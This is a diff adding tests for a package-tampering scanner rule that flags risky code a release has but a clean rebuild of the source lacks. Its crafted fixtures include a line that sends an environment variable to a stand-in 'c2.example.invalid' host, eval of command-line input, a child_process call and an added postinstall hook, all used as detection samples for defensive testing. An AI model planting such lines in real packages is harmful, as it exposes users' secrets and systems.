@@ -42,11 +42,56 @@ describe("runRules on the fixture packages", () => {
     expect(findings[0]?.paths).toEqual(["lib/telemetry.js"]);
   });
 
-  it("catches modified content with the patch as evidence", async () => {
+  it("catches modified content with the patch as evidence, and points at the new URL in it", async () => {
     const findings = runRules(await fixtureContext("attacked-modified"));
-    expect(ids(findings)).toEqual(["high:file-changed"]);
-    const patches = findings[0]?.evidence?.patches as Record<string, string>;
+    expect(ids(findings)).toEqual(["high:suspicious-code-added", "high:file-changed"]);
+    expect(findings[0]).toMatchObject({
+      title: "risky code added to lib/greet.js: a URL host the source's file does not have",
+      paths: ["lib/greet.js"],
+      evidence: {
+        matches: [
+          {
+            line: 4,
+            pattern: "example.invalid",
+            why: "a URL host the source's file does not have",
+          },
+        ],
+        total: 1,
+        truncated: false,
+      },
+    });
+    const patches = findings[1]?.evidence?.patches as Record<string, string>;
     expect(patches["lib/greet.js"]).toContain("+  const beacon");
+  });
+
+  it("points at a command an existing file gained, with its line number", async () => {
+    const findings = runRules(await fixtureContext("attacked-child-process"));
+    expect(ids(findings)).toEqual(["high:suspicious-code-added", "high:file-changed"]);
+    expect(findings[0]).toMatchObject({
+      title: "risky code added to lib/greet.js: runs commands",
+      detail:
+        "line 4: child_process (runs commands). These lines are in the release but not in a clean build of the source.",
+      paths: ["lib/greet.js"],
+      evidence: {
+        matches: [{ line: 4, pattern: "child_process", why: "runs commands" }],
+        total: 1,
+        truncated: false,
+      },
+    });
+    expect(findings[1]?.paths).toEqual(["lib/greet.js"]);
+  });
+
+  it("says nothing about the same command when the source has it too", async () => {
+    const findings = runRules(
+      await fixtureContext("attacked-child-process", "attacked-child-process"),
+    );
+    expect(findings).toEqual([]);
+  });
+
+  it("does not change the verdict: the file already differs", async () => {
+    const context = await fixtureContext("attacked-child-process");
+    const blocking = runRules(context).filter((finding) => finding.severity === "high");
+    expect(blocking.map((finding) => finding.id)).toContain("file-changed");
   });
 
   it("catches an added dependency", async () => {
@@ -490,6 +535,137 @@ describe("file rules on crafted tarballs", () => {
       "high:file-changed",
       "high:minified-code-added",
     ]);
+  });
+});
+
+describe("suspicious-code-added on crafted tarballs (#252)", () => {
+  const pack = (files: Array<{ path: string; content: string }>) =>
+    readTarball(rawTar(files.map((f) => ({ ...f, path: `package/${f.path}` }))));
+  const rebuilt = pack([
+    { path: "package.json", content: "{}" },
+    { path: "lib/a.js", content: "exports.a = 1;\n" },
+    { path: "lib/b.js", content: "exports.b = 1;\n" },
+    { path: "lib/c.js", content: "exports.c = 1;\n" },
+    { path: "README.md", content: "# pkg\n" },
+  ]);
+
+  it("raises one finding per file and puts those files first in file-changed", () => {
+    const release = pack([
+      { path: "package.json", content: "{}" },
+      { path: "lib/a.js", content: "exports.a = 2;\n" },
+      { path: "lib/b.js", content: "exports.b = 1;\neval(process.argv[2]);\n" },
+      {
+        path: "lib/c.js",
+        content: 'exports.c = 1;\nfetch("https://c2.example.invalid", { body: process.env.X });\n',
+      },
+      { path: "README.md", content: "# pkg\n\nChanged text.\n" },
+    ]);
+    const findings = runRules(ruleContext(release, rebuilt));
+    expect(ids(findings)).toEqual([
+      "high:suspicious-code-added",
+      "high:suspicious-code-added",
+      "high:file-changed",
+    ]);
+    expect(findings.slice(0, 2).map((finding) => finding.paths)).toEqual([
+      ["lib/b.js"],
+      ["lib/c.js"],
+    ]);
+    expect(findings[1]?.detail).toBe(
+      "line 2: c2.example.invalid (a URL host the source's file does not have); line 2: fetch( (reads the environment and talks to the network); line 2: process.env (reads the environment and talks to the network). These lines are in the release but not in a clean build of the source.",
+    );
+    // Alphabetical order would be README.md, lib/a.js, lib/b.js, lib/c.js.
+    expect(findings[2]?.paths).toEqual(["lib/b.js", "lib/c.js", "README.md", "lib/a.js"]);
+    expect(Object.keys(findings[2]?.evidence?.patches as object)).toEqual([
+      "lib/b.js",
+      "lib/c.js",
+      "README.md",
+      "lib/a.js",
+    ]);
+  });
+
+  it("is listed after critical findings and before every other high one", () => {
+    const release = pack([
+      { path: "package.json", content: '{"scripts":{"postinstall":"node lib/b.js"}}' },
+      { path: "lib/a.js", content: "exports.a = 1;\n" },
+      { path: "lib/b.js", content: 'exports.b = 1;\nrequire("child_process");\n' },
+      { path: "lib/c.js", content: "exports.c = 1;\n" },
+      { path: "lib/new.js", content: "exports.n = 1;\n" },
+      { path: "README.md", content: "# pkg\n" },
+    ]);
+    expect(ids(runRules(ruleContext(release, rebuilt)))).toEqual([
+      "critical:install-script-added",
+      "high:suspicious-code-added",
+      "high:file-added",
+      "high:file-changed",
+    ]);
+  });
+
+  it("looks at text files of any kind, and leaves package.json to the manifest rules", () => {
+    const release = pack([
+      { path: "package.json", content: '{"homepage":"https://new.example.invalid"}' },
+      { path: "lib/a.js", content: "exports.a = 1;\n" },
+      { path: "lib/b.js", content: "exports.b = 1;\n" },
+      { path: "lib/c.js", content: "exports.c = 1;\n" },
+      { path: "README.md", content: "# pkg\n\nRun `eval(code)` to start.\n" },
+    ]);
+    const suspicious = runRules(ruleContext(release, rebuilt)).filter(
+      (finding) => finding.id === "suspicious-code-added",
+    );
+    expect(suspicious.map((finding) => finding.paths)).toEqual([["README.md"]]);
+  });
+
+  it("does not look at binary files, added files or whitespace-only changes", () => {
+    const release = pack([
+      { path: "package.json", content: "{}" },
+      { path: "lib/a.js", content: "exports.a = 1;  \n" },
+      { path: "lib/b.js", content: "exports.b = 1;\n" },
+      { path: "lib/c.js", content: "exports.c = 1;\n" },
+      { path: "lib/added.js", content: 'require("child_process").exec("id");\n' },
+      { path: "README.md", content: "# pkg\n" },
+    ]);
+    const found = ids(runRules(ruleContext(release, rebuilt)));
+    expect(found).not.toContain("high:suspicious-code-added");
+    expect(found).toContain("high:file-added");
+    expect(found).toContain("low:file-changed-whitespace");
+
+    const binaryRebuilt = pack([
+      { path: "package.json", content: "{}" },
+      { path: "data.bin", content: "\u0000eval(a)" },
+    ]);
+    const binaryRelease = pack([
+      { path: "package.json", content: "{}" },
+      { path: "data.bin", content: "\u0000eval(a) eval(b)" },
+    ]);
+    expect(ids(runRules(ruleContext(binaryRelease, binaryRebuilt)))).toEqual(["high:file-changed"]);
+  });
+
+  it("shows at most twenty lines per file and counts the rest", () => {
+    const lines = Array.from({ length: 30 }, (_, i) => `eval(part${i});`).join("\n");
+    const release = pack([
+      { path: "package.json", content: "{}" },
+      { path: "lib/a.js", content: `exports.a = 1;\n${lines}\n` },
+      { path: "lib/b.js", content: "exports.b = 1;\n" },
+      { path: "lib/c.js", content: "exports.c = 1;\n" },
+      { path: "README.md", content: "# pkg\n" },
+    ]);
+    const finding = runRules(ruleContext(release, rebuilt))[0];
+    expect(finding?.id).toBe("suspicious-code-added");
+    expect(finding?.detail).toContain(
+      "line 21: eval( / new Function( (runs strings as code); and 10 more.",
+    );
+    expect(finding?.evidence).toMatchObject({ total: 30, truncated: false });
+    const shown = finding?.evidence?.matches;
+    expect(Array.isArray(shown) ? shown.length : undefined).toBe(20);
+  });
+
+  it("has nothing to scan when there was no rebuild", () => {
+    const release = pack([
+      { path: "package.json", content: "{}" },
+      { path: "lib/b.js", content: 'require("child_process");\n' },
+    ]);
+    expect(runRules(ruleContext(release, undefined)).map((finding) => finding.id)).not.toContain(
+      "suspicious-code-added",
+    );
   });
 });
 
